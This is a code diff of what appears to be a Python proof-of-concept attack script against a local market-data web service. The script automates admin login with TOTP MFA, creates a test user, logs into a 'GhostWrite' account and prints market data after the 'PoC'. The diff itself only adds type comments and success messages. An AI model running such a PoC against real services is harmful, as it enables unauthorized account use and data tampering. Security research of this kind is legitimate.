@@ -51,7 +51,7 @@ def admin_login():
   else:
     if "MFA_REQUIRED" in r.text:
       TOTP_CODE = os.getenv("TOTP_CODE")
-      r           = admin_session.post(f"http://{URL}:8080/api/login", json={"email": f"{ADMIN_MAIL}", "password": f"{ADMIN_PASS}", "totp_code": f"{pyotp.TOTP(TOTP_CODE).now()}"})
+      r           = admin_session.post(f"http://{URL}:8080/api/login", json={"email": f"{ADMIN_MAIL}", "password": f"{ADMIN_PASS}", "totp_code": f"{pyotp.TOTP(TOTP_CODE).now()}"}) # type: ignore
       if r.status_code == 200:
         csrf = admin_session.cookies.get("gtx_csrf")
         jwt  = admin_session.cookies.get("gtx_session")
@@ -79,7 +79,7 @@ def create_test_user(admin_session, tokens):
     secret = data["secret"]
     set_key("GhostWrite/.env", "TOTP", f"True")
     set_key("GhostWrite/.env", "TOTP_CODE", f"{secret}")
-    code   = pyotp.TOTP(secret).now()
+    code   = pyotp.TOTP(secret).now() # type: ignore
     admin_session.post(f"http://{URL}:8080/api/mfa/enable", json={"code": f"{code}"}, headers={"X-CSRF-Token": f"{tokens[1]}"})
     admin_session, tokens = admin_login()
   def check_user_status():
@@ -109,7 +109,7 @@ def Ghost_Write():
     jwt  = ghost_session.cookies.get("gtx_session")
     tokens.append(jwt)
     tokens.append(csrf)
-    ghost.status("\033[92mGhostWrite Login was successfull\033[0m")
+    ghost.success("\033[92mGhostWrite Login was successfull\033[0m")
     time.sleep(1)
   else:
     ghost.failure("Login on GhostWrite account failed")
@@ -122,6 +122,7 @@ def Ghost_Write():
     ghost_session.get(f"http://{URL}:8080/api/market/{market_data[i]["symbol"]}")
   market_data_r = ghost_session.get(f"http://{URL}:8080/api/market-data")
   log.info(f"Market Data After PoC: \033[95m{market_data_r.text}\033[0m")
+  log.success("PoC was successfully executed")
 
 
 if __name__ == "__main__":
